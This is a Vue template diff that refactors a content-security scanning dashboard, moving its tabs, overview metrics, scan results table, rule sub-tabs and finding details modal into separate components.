-      <button
-        @click="mainTab = 'overview'"
-        :class="cn(
-          'flex items-center gap-2 px-4 py-3 text-xs sm:text-sm font-bold border-b-2 transition-all cursor-pointer whitespace-nowrap',
-          mainTab === 'overview'
-            ? 'border-primary text-primary font-extrabold'
-            : 'border-transparent text-muted-foreground hover:text-foreground hover:border-border'
-        )"
-      >
-        <SlidersHorizontal class="w-4 h-4" />
-        <span>Overview</span>
-      </button>
-
-      <button
-        @click="mainTab = 'results'"
-        :class="cn(
-          'flex items-center gap-2 px-4 py-3 text-xs sm:text-sm font-bold border-b-2 transition-all cursor-pointer whitespace-nowrap',
-          mainTab === 'results'
-            ? 'border-primary text-primary font-extrabold'
-            : 'border-transparent text-muted-foreground hover:text-foreground hover:border-border'
-        )"
-      >
-        <AlertTriangle class="w-4 h-4" />
-        <span>Scan Results</span>
-        <span class="px-2 py-0.5 rounded-full text-[10px] font-extrabold bg-rose-500/15 text-rose-600 dark:text-rose-400 border border-rose-500/30 ml-1">
-          {{ summaryMetrics.critical + summaryMetrics.high + summaryMetrics.needsReview }}
-        </span>
-      </button>
-
-      <button
-        v-if="canViewFindings"
-        @click="mainTab = 'findings'"
-        :class="cn(
-          'flex items-center gap-2 px-4 py-3 text-xs sm:text-sm font-bold border-b-2 transition-all cursor-pointer whitespace-nowrap',
-          mainTab === 'findings'
-            ? 'border-primary text-primary font-extrabold'
-            : 'border-transparent text-muted-foreground hover:text-foreground hover:border-border'
-        )"
-      >
-        <AlertCircle class="w-4 h-4" />
-        <span>Findings</span>
-        <span class="px-2 py-0.5 rounded-full text-[10px] font-extrabold bg-rose-500/15 text-rose-600 dark:text-rose-400 border border-rose-500/30 ml-1">
-          {{ findingsCount }}
-        </span>
-      </button>
-
-      <button
-        @click="mainTab = 'rules'"
-        :class="cn(
-          'flex items-center gap-2 px-4 py-3 text-xs sm:text-sm font-bold border-b-2 transition-all cursor-pointer whitespace-nowrap',
-          mainTab === 'rules'
-            ? 'border-primary text-primary font-extrabold'
-            : 'border-transparent text-muted-foreground hover:text-foreground hover:border-border'
-        )"
-      >
-        <Code2 class="w-4 h-4" />
-        <span>Detection Rules</span>
-        <span class="px-2 py-0.5 rounded-full text-[10px] font-bold bg-muted text-muted-foreground border border-border ml-1">
-          {{ detectionRulesSummary.total }}
-        </span>
-      </button>
-    </div>
+    <ContentSecurityMainTabs
+      v-model="mainTab"
+      :scan-issue-count="summaryMetrics.critical + summaryMetrics.high + summaryMetrics.needsReview"
+      :findings-count="findingsCount"
+      :rules-total="detectionRulesSummary.total"
+      :can-view-findings="canViewFindings"
+    />
 
     <!-- ========================================== -->
     <!-- SECTION 1: OVERVIEW TAB -->
     <!-- ========================================== -->
-    <div v-show="mainTab === 'overview'" class="space-y-6 animate-in fade-in duration-300">
-      <!-- Summary Metrics Cards -->
-      <div class="grid grid-cols-2 sm:grid-cols-3 lg:grid-cols-5 gap-3 sm:gap-4">
-        <!-- Total Scanned -->
-        <div class="bg-card border border-border rounded-xl p-4 sm:p-5 shadow-xs flex flex-col justify-between">
-          <div class="flex items-center justify-between text-muted-foreground mb-3">
-            <span class="text-[10px] font-bold uppercase tracking-widest">Total Scanned</span>
-            <Layers class="w-4 h-4" />
-          </div>
-          <div>
-            <p class="text-2xl sm:text-3xl font-display font-extrabold text-foreground">
-              {{ summaryMetrics.total.toLocaleString() }}
-            </p>
-            <p class="text-[11px] text-muted-foreground mt-1 font-medium">
-              4,120 Products, 186 Categories
-            </p>
-          </div>
-        </div>
-
-        <!-- Clean Rate -->
-        <div class="bg-card border border-border rounded-xl p-4 sm:p-5 shadow-xs flex flex-col justify-between">
-          <div class="flex items-center justify-between text-emerald-600 dark:text-emerald-400 mb-3">
-            <span class="text-[10px] font-bold uppercase tracking-widest text-muted-foreground">Clean</span>
-            <CheckCircle2 class="w-4 h-4" />
-          </div>
-          <div>
-            <p class="text-2xl sm:text-3xl font-display font-extrabold text-emerald-600 dark:text-emerald-400">
-              {{ summaryMetrics.clean.toLocaleString() }}
-            </p>
-            <p class="text-[11px] text-emerald-600/90 dark:text-emerald-400/90 mt-1 font-semibold">
-              {{ summaryMetrics.cleanPercent }}% Compliant
-            </p>
-          </div>
-        </div>
-
-        <!-- Needs Review -->
-        <div class="bg-card border border-border rounded-xl p-4 sm:p-5 shadow-xs flex flex-col justify-between">
-          <div class="flex items-center justify-between text-amber-600 dark:text-amber-400 mb-3">
-            <span class="text-[10px] font-bold uppercase tracking-widest text-muted-foreground">Needs Review</span>
-            <Info class="w-4 h-4" />
-          </div>
-          <div>
-            <p class="text-2xl sm:text-3xl font-display font-extrabold text-amber-600 dark:text-amber-400">
-              {{ summaryMetrics.needsReview }}
-            </p>
-            <p class="text-[11px] text-muted-foreground mt-1 font-medium">
-              Pending manual inspection
-            </p>
-          </div>
-        </div>
-
-        <!-- High Risk -->
-        <div class="bg-card border border-border rounded-xl p-4 sm:p-5 shadow-xs flex flex-col justify-between">
-          <div class="flex items-center justify-between text-orange-600 dark:text-orange-400 mb-3">
-            <span class="text-[10px] font-bold uppercase tracking-widest text-muted-foreground">High Risk</span>
-            <AlertTriangle class="w-4 h-4" />
-          </div>
-          <div>
-            <p class="text-2xl sm:text-3xl font-display font-extrabold text-orange-600 dark:text-orange-400">
-              {{ summaryMetrics.high }}
-            </p>
-            <p class="text-[11px] text-muted-foreground mt-1 font-medium">
-              Dangerous links & attributes
-            </p>
-          </div>
-        </div>
-
-        <!-- Critical -->
-        <div class="bg-card border border-rose-500/20 bg-rose-500/5 rounded-xl p-4 sm:p-5 shadow-xs flex flex-col justify-between col-span-2 sm:col-span-1">
-          <div class="flex items-center justify-between text-rose-600 dark:text-rose-400 mb-3">
-            <span class="text-[10px] font-bold uppercase tracking-widest text-rose-600 dark:text-rose-400">Critical</span>
-            <AlertOctagon class="w-4 h-4" />
-          </div>
-          <div>
-            <p class="text-2xl sm:text-3xl font-display font-extrabold text-rose-600 dark:text-rose-400">
-              {{ summaryMetrics.critical }}
-            </p>
-            <p class="text-[11px] text-rose-600/90 dark:text-rose-400/90 mt-1 font-semibold">
-              Immediate action required
-            </p>
-          </div>
-        </div>
-      </div>
-
-      <!-- Middle Grid: Detection Breakdown & Scanner Status -->
-      <div class="grid grid-cols-1 lg:grid-cols-12 gap-6">
-        <!-- Detection Method Breakdown -->
-        <div class="lg:col-span-4 bg-card border border-border rounded-2xl p-5 shadow-xs flex flex-col justify-between space-y-4">
-          <div>
-            <h3 class="text-sm font-bold text-foreground flex items-center gap-2">
-              <ShieldAlert class="w-4 h-4 text-primary" />
-              Threats by Detector Type
-            </h3>
-            <p class="text-xs text-muted-foreground mt-0.5">Distribution of flagged payloads across rules</p>
-          </div>
-
-          <div class="space-y-3">
-            <div>
-              <div class="flex items-center justify-between text-xs font-semibold mb-1">
-                <span class="text-foreground">Blacklisted Domains</span>
-                <span class="text-muted-foreground">3 items</span>
-              </div>
-              <div class="w-full h-1.5 bg-muted rounded-full overflow-hidden">
-                <div class="h-full bg-rose-500 rounded-full" style="width: 40%"></div>
-              </div>
-            </div>
-
-            <div>
-              <div class="flex items-center justify-between text-xs font-semibold mb-1">
-                <span class="text-foreground">Dangerous HTML Tags (script/iframe)</span>
-                <span class="text-muted-foreground">2 items</span>
-              </div>
-              <div class="w-full h-1.5 bg-muted rounded-full overflow-hidden">
-                <div class="h-full bg-orange-500 rounded-full" style="width: 25%"></div>
-              </div>
-            </div>
-
-            <div>
-              <div class="flex items-center justify-between text-xs font-semibold mb-1">
-                <span class="text-foreground">Event Handlers & JS Attributes</span>
-                <span class="text-muted-foreground">2 items</span>
-              </div>
-              <div class="w-full h-1.5 bg-muted rounded-full overflow-hidden">
-                <div class="h-full bg-amber-500 rounded-full" style="width: 25%"></div>
-              </div>
-            </div>
-
-            <div>
-              <div class="flex items-center justify-between text-xs font-semibold mb-1">
-                <span class="text-foreground">Spam & Phishing Keywords</span>
-                <span class="text-muted-foreground">2 items</span>
-              </div>
-              <div class="w-full h-1.5 bg-muted rounded-full overflow-hidden">
-                <div class="h-full bg-blue-500 rounded-full" style="width: 25%"></div>
-              </div>
-            </div>
-          </div>
-
-          <div class="pt-3 border-t border-border flex items-center justify-between">
-            <span class="text-xs text-muted-foreground font-medium">Active Rule Sets</span>
-            <button 
-              @click="mainTab = 'rules'" 
-              class="text-xs font-bold text-primary hover:underline flex items-center gap-1"
-            >
-              Configure Rules <ArrowRight class="w-3 h-3" />
-            </button>
-          </div>
-        </div>
-
-        <!-- Recent Findings Compact Section -->
-        <div class="lg:col-span-8 bg-card border border-border rounded-2xl p-5 shadow-xs space-y-4">
-          <div class="flex items-center justify-between">
-            <div>
-              <h3 class="text-sm font-bold text-foreground flex items-center gap-2">
-                <AlertTriangle class="w-4 h-4 text-amber-500" />
-                Recent Flagged Findings
-              </h3>
-              <p class="text-xs text-muted-foreground mt-0.5">Latest high-priority security exceptions</p>
-            </div>
-            <button 
-              @click="mainTab = 'results'"
-              class="text-xs font-bold text-primary hover:underline flex items-center gap-1"
-            >
-              View All ({{ contentScansCount }}) <ArrowRight class="w-3 h-3" />
-            </button>
-          </div>
-
-          <!-- Compact List of Findings -->
-          <div class="divide-y divide-border border border-border rounded-xl overflow-hidden">
-            <div 
-              v-for="item in recentFindings" 
-              :key="item.id"
-              @click="openFindingDetail(item)"
-              class="p-3.5 hover:bg-muted/30 transition-colors flex flex-col sm:flex-row sm:items-center justify-between gap-3 cursor-pointer group"
-            >
-              <div class="flex items-start gap-3 min-w-0">
-                <div 
-                  :class="cn(
-                    'w-8 h-8 rounded-lg flex items-center justify-center shrink-0 mt-0.5',
-                    item.status === 'Critical' ? 'bg-rose-500/10 text-rose-600' :
-                    item.status === 'High Risk' ? 'bg-orange-500/10 text-orange-600' :
-                    item.status === 'Needs Review' ? 'bg-amber-500/10 text-amber-600' : 'bg-emerald-500/10 text-emerald-600'
-                  )"
-                >
-                  <component :is="getStatusBadge(item.status).icon" class="w-4 h-4" />
-                </div>
-                <div class="min-w-0 space-y-0.5">
-                  <div class="flex items-center gap-2 flex-wrap">
-                    <span class="text-xs font-bold text-foreground group-hover:text-primary transition-colors truncate max-w-[280px] sm:max-w-[340px]">
-                      {{ item.contentName }}
-                    </span>
-                    <span class="text-[10px] font-mono text-muted-foreground bg-muted px-1.5 py-0.5 rounded">
-                      {{ item.field }}
-                    </span>
-                  </div>
-                  <p class="text-xs text-muted-foreground line-clamp-1">
-                    {{ item.description }}
-                  </p>
-                </div>
-              </div>
-
-              <div class="flex items-center justify-between sm:justify-end gap-3 shrink-0 pt-2 sm:pt-0 border-t sm:border-t-0 border-border/50">
-                <div class="text-right">
-                  <span 
-                    :class="cn(
-                      'px-2 py-0.5 rounded-full text-[10px] font-extrabold uppercase tracking-wider border',
-                      item.status === 'Critical' ? 'bg-rose-500/10 text-rose-600 border-rose-500/20' :
-                      item.status === 'High Risk' ? 'bg-orange-500/10 text-orange-600 border-orange-500/20' :
-                      item.status === 'Needs Review' ? 'bg-amber-500/10 text-amber-600 border-amber-500/20' : 'bg-emerald-500/10 text-emerald-600 border-emerald-500/20'
-                    )"
-                  >
-                    {{ item.status }}
-                  </span>
-                  <p class="text-[10px] text-muted-foreground mt-0.5">{{ item.scannedAt }}</p>
-                </div>
-                <button 
-                  class="p-1.5 rounded-lg text-muted-foreground group-hover:text-primary hover:bg-muted transition-colors"
-                  title="View finding details"
-                >
-                  <ChevronRight class="w-4 h-4" />
-                </button>
-              </div>
-            </div>
-          </div>
-        </div>
-      </div>
-    </div>
+    <ContentSecurityOverviewTab
+      v-show="mainTab === 'overview'"
+      :summary-metrics="summaryMetrics"
+      :recent-findings="recentFindings"
+      :content-scans-count="contentScansCount"
+      @go-to-rules="mainTab = 'rules'"
+      @go-to-results="mainTab = 'results'"
+      @open-finding="openFindingDetail"
+    />
 
     <!-- ========================================== -->
     <!-- SECTION 2: SCAN RESULTS TAB -->
     <!-- ========================================== -->
-    <div v-show="mainTab === 'results'" class="space-y-4 animate-in fade-in duration-300">
-      <!-- Search & Filters Toolbar -->
-      <div class="bg-card border border-border rounded-2xl p-3.5 shadow-xs space-y-3">
-        <div class="flex flex-col lg:flex-row items-stretch lg:items-center justify-between gap-3">
-          <!-- Search Box -->
-          <div class="relative flex-1">
-            <Search class="w-4 h-4 absolute left-3.5 top-1/2 -translate-y-1/2 text-muted-foreground" />
-            <input 
-              v-model="searchQuery"
-              type="text" 
-              placeholder="Search content name, ID, or field name..." 
-              class="w-full h-9 pl-9 pr-4 bg-background border border-input rounded-lg text-xs font-medium text-foreground outline-none focus:ring-2 focus:ring-ring/20 transition-all"
-            />
-            <button 
-              v-if="searchQuery" 
-              @click="searchQuery = ''"
-              class="absolute right-3 top-1/2 -translate-y-1/2 text-muted-foreground hover:text-foreground"
-            >
-              <X class="w-3.5 h-3.5" />
-            </button>
-          </div>
-
-          <!-- Filter Dropdowns Row -->
-          <div class="flex items-center gap-2 flex-wrap sm:flex-nowrap">
-            <!-- Content Type -->
-            <select 
-              v-model="filterContentType"
-              class="h-9 px-2.5 bg-background border border-input rounded-lg text-xs font-semibold text-foreground outline-none focus:ring-2 focus:ring-ring/20 cursor-pointer"
-            >
-              <option value="all">All Types</option>
-              <option value="Product">Products</option>
-              <option value="Category">Categories</option>
-            </select>
-
-            <!-- Status Filter -->
-            <select 
-              v-model="filterStatus"
-              class="h-9 px-2.5 bg-background border border-input rounded-lg text-xs font-semibold text-foreground outline-none focus:ring-2 focus:ring-ring/20 cursor-pointer"
-            >
-              <option value="all">All Statuses</option>
-              <option value="Critical">Critical</option>
-              <option value="High Risk">High Risk</option>
-              <option value="Needs Review">Needs Review</option>
-              <option value="Clean">Clean</option>
-              <option value="Resolved">Resolved</option>
-            </select>
-
-            <!-- Page Size Selector -->
-            <div class="flex items-center gap-1.5 border-l border-border pl-2 shrink-0">
-              <span class="text-[10px] uppercase font-bold tracking-wider text-muted-foreground hidden sm:inline">Show:</span>
-              <select 
-                v-model="itemsPerPage"
-                class="h-9 px-2 bg-background border border-input rounded-lg text-xs font-semibold text-foreground outline-none focus:ring-2 focus:ring-ring/20 cursor-pointer"
-              >
-                <option :value="5">5 / page</option>
-                <option :value="10">10 / page</option>
-                <option :value="25">25 / page</option>
-                <option :value="50">50 / page</option>
-              </select>
-            </div>
-
-            <!-- Reset Button -->
-            <button 
-              v-if="searchQuery || filterContentType !== 'all' || filterStatus !== 'all'"
-              @click="resetFilters"
-              class="h-9 px-3 text-xs font-bold text-muted-foreground hover:text-foreground hover:bg-muted rounded-lg transition-colors shrink-0"
-              title="Reset all filters"
-            >
-              Reset
-            </button>
-          </div>
-        </div>
-      </div>
-
-      <!-- Main Scan Table -->
-      <div class="bg-card border border-border rounded-xl overflow-hidden shadow-xs">
-        <UiTable 
-          :columns="scanResultColumns" 
-          :data="contentScansData"
-          empty-text="No content scans found"
-          empty-description="No items match your active filters or search criteria."
-          :loading="isContentScansLoading"
-        >
-          <!-- Status Cell -->
-          <template #cell-status="{ item }">
-            <span 
-              :class="cn(
-                'inline-flex items-center gap-1.5 px-2.5 py-1 rounded-full text-[10px] font-extrabold uppercase tracking-wider border whitespace-nowrap',
-                item.status === 'Critical' ? 'bg-rose-500/10 text-rose-600 dark:text-rose-400 border-rose-500/30' :
-                item.status === 'High Risk' ? 'bg-orange-500/10 text-orange-600 dark:text-orange-400 border-orange-500/30' :
-                item.status === 'Needs Review' ? 'bg-amber-500/10 text-amber-600 dark:text-amber-400 border-amber-500/30' :
-                item.status === 'Clean' ? 'bg-emerald-500/10 text-emerald-600 dark:text-emerald-400 border-emerald-500/30' :
-                'bg-blue-500/10 text-blue-600 dark:text-blue-400 border-blue-500/30'
-              )"
-            >
-              {{ item.status }}
-            </span>
-          </template>
-
-          <!-- Risk Score Cell -->
-          <template #cell-risk_score="{ item }">
-            <div class="flex items-center gap-2">
-              <div class="w-12 h-2 bg-muted rounded-full overflow-hidden">
-                <div 
-                  :class="cn(
-                    'h-full rounded-full',
-                    item.risk_score >= 80 ? 'bg-rose-500' :
-                    item.risk_score >= 50 ? 'bg-amber-500' : 'bg-emerald-500'
-                  )"
-                  :style="{ width: `${item.risk_score}%` }"
-                ></div>
-              </div>
-              <span class="text-xs font-mono font-bold text-foreground">
-                {{ item.risk_score }}
-              </span>
-            </div>
-          </template>
-
-          <!-- Scanned At Cell -->
-          <template #cell-scanned_at="{ item }">
-            <span class="text-xs text-muted-foreground font-mono">
-              {{ new Date(item.scanned_at).toLocaleString() }}
-            </span>
-          </template>
-
-          <!-- Actions Cell -->
-          <template #cell-actions="{ item }">
-            <div class="flex items-center justify-end gap-1.5">
-              <button 
-                @click.stop="openScanDetail(item)"
-                class="p-1.5 rounded-lg text-muted-foreground hover:text-foreground hover:bg-muted transition-colors cursor-pointer"
-                title="View scan details"
-                aria-label="View scan details"
-              >
-                <Eye class="w-4 h-4" />
-              </button>
-            </div>
-          </template>
-        </UiTable>
-
-        <!-- Pagination Controls -->
-        <div class="px-4 py-3 border-t border-border bg-muted/20 flex items-center justify-between">
-          <UiPagination 
-            :current-page="currentPage"
-            :total-pages="contentScansPages"
-            :total-count="contentScansCount"
-            :items-per-page="itemsPerPage"
-            item-label="scans"
-            @update:current-page="currentPage = $event"
-          />
-        </div>
-      </div>
-    </div>
+    <ContentScanResultsPanel
+      v-show="mainTab === 'results'"
+      v-model:search-query="searchQuery"
+      v-model:filter-content-type="filterContentType"
+      v-model:filter-status="filterStatus"
+      v-model:items-per-page="itemsPerPage"
+      v-model:current-page="currentPage"
+      :scans="contentScansData"
+      :loading="isContentScansLoading"
+      :total-pages="contentScansPages"
+      :total-count="contentScansCount"
+      @reset="resetFilters"
+      @view-detail="openScanDetail"
+    />
 
     <!-- ========================================== -->
     <!-- SECTION: FINDINGS TAB -->
@@ -1795,55 +813,12 @@ const handleScanCompleted = async () => {
     <!-- ========================================== -->
     <div v-show="mainTab === 'rules'" class="space-y-6 animate-in fade-in duration-300">
       <!-- Sub-Tabs for Detection Rules -->
-      <div class="flex flex-col sm:flex-row sm:items-center justify-between gap-4 border-b border-border pb-3">
-        <div class="flex items-center gap-2 overflow-x-auto custom-scrollbar pb-1 sm:pb-0">
-          <button 
-            v-for="sub in visibleSubTabs"
-            :key="sub.id"
-            @click="rulesSubTab = sub.id as any"
-            :class="cn(
-              'px-3.5 py-2 rounded-xl text-xs font-bold transition-all cursor-pointer whitespace-nowrap flex items-center gap-1.5',
-              rulesSubTab === sub.id 
-                ? 'bg-primary text-primary-foreground shadow-sm' 
-                : 'text-muted-foreground hover:text-foreground hover:bg-muted'
-            )"
-          >
-            <span>{{ sub.label }}</span>
-            <span 
-              :class="cn(
-                'px-1.5 py-0.2 rounded-full text-[10px] font-bold',
-                rulesSubTab === sub.id ? 'bg-primary-foreground/20 text-primary-foreground' : 'bg-muted text-muted-foreground'
-              )"
-            >
-              {{ sub.count }}
-            </span>
-          </button>
-        </div>
-
-        <UiButton 
-          v-if="(rulesSubTab === 'keywords' && canAddKeywordRule) || (rulesSubTab === 'domains' && canAddDomainRule) || (rulesSubTab === 'hidden_content' && canAddHiddenContentRule) || (rulesSubTab === 'obfuscation' && canAddObfuscationRule) || (rulesSubTab === 'redirects' && canAddRedirectRule) || (rulesSubTab === 'attributes' && canAddHtmlAttributeRule) || (rulesSubTab === 'html' && canAddHtmlTagRule)"
-          @click="openAddRuleModal(
-            rulesSubTab === 'keywords' ? 'keyword' :
-            rulesSubTab === 'domains' ? 'domain' :
-            rulesSubTab === 'hidden_content' ? 'hidden_content' :
-            rulesSubTab === 'obfuscation' ? 'obfuscation' :
-            rulesSubTab === 'html' ? 'html' :
-            rulesSubTab === 'attributes' ? 'attribute' : 'redirect'
-          )"
-          size="sm"
-          class="h-9 px-4 gap-1.5 font-bold text-xs shrink-0"
-        >
-          <Plus class="w-3.5 h-3.5" />
-          <span>Add {{ 
-            rulesSubTab === 'keywords' ? 'Keyword' :
-            rulesSubTab === 'domains' ? 'Domain' :
-            rulesSubTab === 'hidden_content' ? 'Hidden Content Rule' :
-            rulesSubTab === 'obfuscation' ? 'Obfuscation Rule' :
-            rulesSubTab === 'html' ? 'HTML Tag' :
-            rulesSubTab === 'attributes' ? 'Attribute' : 'Redirect Rule'
-          }}</span>
-        </UiButton>
-      </div>
+      <DetectionRulesSubTabBar
+        v-model="rulesSubTab"
+        :tabs="visibleSubTabs"
+        :can-add="canAddCurrentRule"
+        @add="openAddRuleModal"
+      />
 
       <!-- Sub-Tabs Panels -->
       <KeywordRulesTab 
@@ -1891,519 +866,56 @@ const handleScanCompleted = async () => {
       />
     </div>
 
+
     <!-- ========================================== -->
     <!-- MODAL: FINDING DETAILS -->
     <!-- ========================================== -->
-    <UiAdminModal
+    <FindingDetailModal
       :is-open="findingModalState.isView.value"
-      :title="isFindingDetailsLoading ? 'Loading Finding...' : (selectedFindingDetail ? `Finding #${selectedFindingDetail.id}` : 'Finding Details')"
-      :subtitle="selectedFindingDetail ? `${selectedFindingDetail.content_type} Content Security Inspection Details` : 'Detailed security inspection parameters and review lifecycle metadata.'"
-      max-width="max-w-3xl"
+      :loading="isFindingDetailsLoading"
+      :finding="selectedFindingDetail"
+      :can-review="canReviewFinding"
+      :can-resolve="canResolveFinding"
       @close="closeFindingDetail"
-    >
-      <!-- Loading State -->
-      <div v-if="isFindingDetailsLoading" class="p-12 flex flex-col items-center justify-center gap-3 text-center">
-        <Loader2 class="w-8 h-8 animate-spin text-primary" />
-        <p class="text-xs font-semibold text-muted-foreground">Retrieving finding details from security engine...</p>
-      </div>
-
-      <!-- Error / Not Found State -->
-      <div v-else-if="!selectedFindingDetail" class="p-12 flex flex-col items-center justify-center gap-3 text-center">
-        <div class="w-12 h-12 rounded-2xl bg-destructive/10 text-destructive flex items-center justify-center">
-          <AlertCircle class="w-6 h-6" />
-        </div>
-        <p class="text-sm font-bold text-foreground">Finding Not Found</p>
-        <p class="text-xs text-muted-foreground">Could not load the requested finding details from the security engine.</p>
-        <button 
-          type="button"
-          @click="closeFindingDetail"
-          class="mt-2 h-9 px-4 bg-muted hover:bg-muted/80 text-foreground rounded-xl text-xs font-bold transition-colors cursor-pointer"
-        >
-          Close
-        </button>
-      </div>
-
-      <!-- Loaded Details State -->
-      <div v-else class="p-6 space-y-6 overflow-y-auto max-h-[75vh]">
-        <!-- Overview Banner -->
-        <div class="bg-muted/40 border border-border rounded-2xl p-4 flex flex-col sm:flex-row sm:items-center justify-between gap-4">
-          <div class="space-y-1.5 min-w-0">
-            <div class="flex flex-wrap items-center gap-2">
-              <span :class="cn('px-2.5 py-0.5 rounded-full text-[10px] font-extrabold uppercase tracking-wider border', getSeverityBadge(selectedFindingDetail.severity))">
-                {{ selectedFindingDetail.severity }} Severity
-              </span>
-              <span :class="cn('px-2.5 py-0.5 rounded-full text-[10px] font-extrabold uppercase tracking-wider border', getFindingReviewStatusBadge(selectedFindingDetail.review_status).class)">
-                {{ getFindingReviewStatusBadge(selectedFindingDetail.review_status).label }}
-              </span>
-              <span class="px-2 py-0.5 rounded-full text-[10px] font-mono font-semibold bg-muted text-foreground border border-border">
-                {{ selectedFindingDetail.detector }}
-              </span>
-            </div>
-            <h3 class="text-base font-bold text-foreground flex items-center gap-2">
-              <span>Finding #{{ selectedFindingDetail.id }}</span>
-              <span class="text-xs font-normal text-muted-foreground font-mono">(Scan #{{ selectedFindingDetail.scan }})</span>
-            </h3>
-            <p class="text-xs text-muted-foreground font-mono">
-              Target: <strong class="text-foreground">{{ selectedFindingDetail.content_type }}</strong> #{{ selectedFindingDetail.object_id }} &bull; Field: <strong class="text-foreground">{{ selectedFindingDetail.field_name }}</strong>
-            </p>
-          </div>
-        </div>
-
-        <!-- Finding Information Section -->
-        <div class="space-y-2">
-          <span class="text-[10px] font-bold uppercase tracking-wider text-muted-foreground">Finding Information</span>
-          <div class="bg-card border border-border rounded-xl p-4 grid grid-cols-1 sm:grid-cols-2 gap-4 text-xs">
-            <div class="space-y-1">
-              <span class="font-semibold text-muted-foreground">Finding ID:</span>
-              <p class="font-mono text-foreground font-bold pl-1">#{{ selectedFindingDetail.id }}</p>
-            </div>
-
-            <div class="space-y-1">
-              <span class="font-semibold text-muted-foreground">Related Scan ID:</span>
-              <p class="font-mono text-foreground font-bold pl-1">Scan #{{ selectedFindingDetail.scan }}</p>
-            </div>
-
-            <div class="space-y-1">
-              <span class="font-semibold text-muted-foreground">Content Type:</span>
-              <p class="text-foreground font-medium pl-1">{{ selectedFindingDetail.content_type }}</p>
-            </div>
-
-            <div class="space-y-1">
-              <span class="font-semibold text-muted-foreground">Object ID:</span>
-              <p class="font-mono text-foreground font-medium pl-1">{{ selectedFindingDetail.object_id }}</p>
-            </div>
-
-            <div class="space-y-1">
-              <span class="font-semibold text-muted-foreground">Field Name:</span>
-              <p class="font-mono text-foreground font-medium pl-1">{{ selectedFindingDetail.field_name }}</p>
-            </div>
-
-            <div class="space-y-1">
-              <span class="font-semibold text-muted-foreground">Detector:</span>
-              <p class="text-foreground font-medium pl-1">{{ selectedFindingDetail.detector }}</p>
-            </div>
-
-            <div class="space-y-1">
-              <span class="font-semibold text-muted-foreground">Rule ID Value:</span>
-              <p class="font-mono text-foreground font-medium pl-1">{{ selectedFindingDetail.rule_id_value || '—' }}</p>
-            </div>
-
-            <div class="space-y-1">
-              <span class="font-semibold text-muted-foreground">Rule Value:</span>
-              <p class="font-mono text-foreground font-medium pl-1">{{ selectedFindingDetail.rule_value || '—' }}</p>
-            </div>
-
-            <div class="space-y-1">
-              <span class="font-semibold text-muted-foreground">Category:</span>
-              <p class="text-foreground font-medium pl-1">{{ selectedFindingDetail.category || '—' }}</p>
-            </div>
-
-            <div class="space-y-1">
-              <span class="font-semibold text-muted-foreground">Severity:</span>
-              <div class="pl-1">
-                <span :class="cn('px-2 py-0.5 rounded-full text-[10px] font-extrabold uppercase tracking-wider border', getSeverityBadge(selectedFindingDetail.severity))">
-                  {{ selectedFindingDetail.severity }}
-                </span>
-              </div>
-            </div>
-
-            <div class="space-y-1 sm:col-span-2">
-              <span class="font-semibold text-muted-foreground">Matched Value:</span>
-              <div class="bg-muted/50 p-2.5 rounded-lg border border-border">
-                <code class="font-mono text-rose-600 dark:text-rose-400 text-xs font-semibold break-all">
-                  {{ selectedFindingDetail.matched_value || '—' }}
-                </code>
-              </div>
-            </div>
-
-            <div class="space-y-1 sm:col-span-2">
-              <span class="font-semibold text-muted-foreground">Detection Message:</span>
-              <p class="text-foreground font-medium pl-1 leading-relaxed">{{ selectedFindingDetail.message || '—' }}</p>
-            </div>
-          </div>
-        </div>
-
-        <!-- Detection Metadata Section -->
-        <div class="space-y-2">
-          <span class="text-[10px] font-bold uppercase tracking-wider text-muted-foreground">Metadata</span>
-          <div class="bg-card border border-border rounded-xl p-4">
-            <div v-if="selectedFindingDetail.metadata && typeof selectedFindingDetail.metadata === 'object' && Object.keys(selectedFindingDetail.metadata).length > 0">
-              <pre class="text-xs font-mono bg-muted/60 p-3 rounded-lg overflow-x-auto text-foreground leading-relaxed">{{ JSON.stringify(selectedFindingDetail.metadata, null, 2) }}</pre>
-            </div>
-            <p v-else class="text-xs text-muted-foreground italic">—</p>
-          </div>
-        </div>
-
-        <!-- Review Information Section -->
-        <div class="space-y-2">
-          <span class="text-[10px] font-bold uppercase tracking-wider text-muted-foreground">Review Information</span>
-          <div class="bg-card border border-border rounded-xl p-4 grid grid-cols-1 sm:grid-cols-2 gap-4 text-xs">
-            <div class="space-y-1">
-              <span class="font-semibold text-muted-foreground">Review Status:</span>
-              <div class="pl-1">
-                <span :class="cn('px-2.5 py-0.5 rounded-full text-[10px] font-extrabold uppercase tracking-wider border', getFindingReviewStatusBadge(selectedFindingDetail.review_status).class)">
-                  {{ getFindingReviewStatusBadge(selectedFindingDetail.review_status).label }}
-                </span>
-              </div>
-            </div>
-
-            <div class="space-y-1">
-              <span class="font-semibold text-muted-foreground">Reviewed By:</span>
-              <p class="text-foreground font-medium pl-1">{{ selectedFindingDetail.reviewed_by || '—' }}</p>
-            </div>
-
-            <div class="space-y-1">
-              <span class="font-semibold text-muted-foreground">Reviewed At:</span>
-              <p class="font-mono text-foreground font-medium pl-1">{{ selectedFindingDetail.reviewed_at ? formatDate(selectedFindingDetail.reviewed_at) : '—' }}</p>
-            </div>
-
-            <div class="space-y-1 sm:col-span-2">
-              <span class="font-semibold text-muted-foreground">Review Note:</span>
-              <p class="text-foreground font-medium pl-1 leading-relaxed">{{ selectedFindingDetail.review_note || '—' }}</p>
-            </div>
-          </div>
-        </div>
-
-        <!-- Audit & Lifecycle Timestamps -->
-        <div class="space-y-2">
-          <span class="text-[10px] font-bold uppercase tracking-wider text-muted-foreground">Timestamps</span>
-          <div class="bg-muted/30 border border-border rounded-xl p-4 grid grid-cols-1 sm:grid-cols-2 gap-4 text-xs">
-            <div class="space-y-1">
-              <div class="flex items-center gap-1.5 text-muted-foreground">
-                <Calendar class="w-3.5 h-3.5" />
-                <span class="font-semibold">Created At:</span>
-              </div>
-              <p class="font-mono text-foreground font-medium pl-5">{{ formatDate(selectedFindingDetail.created_at) }}</p>
-            </div>
-
-            <div class="space-y-1">
-              <div class="flex items-center gap-1.5 text-muted-foreground">
-                <Calendar class="w-3.5 h-3.5" />
-                <span class="font-semibold">Updated At:</span>
-              </div>
-              <p class="font-mono text-foreground font-medium pl-5">{{ formatDate(selectedFindingDetail.updated_at) }}</p>
-            </div>
-          </div>
-        </div>
-
-        <!-- Modal Footer -->
-        <div class="pt-4 border-t border-border flex items-center justify-between">
-          <div class="flex items-center gap-2">
-            <button 
-              v-if="canReviewFinding"
-              type="button"
-              @click="openFindingReview(selectedFindingDetail)"
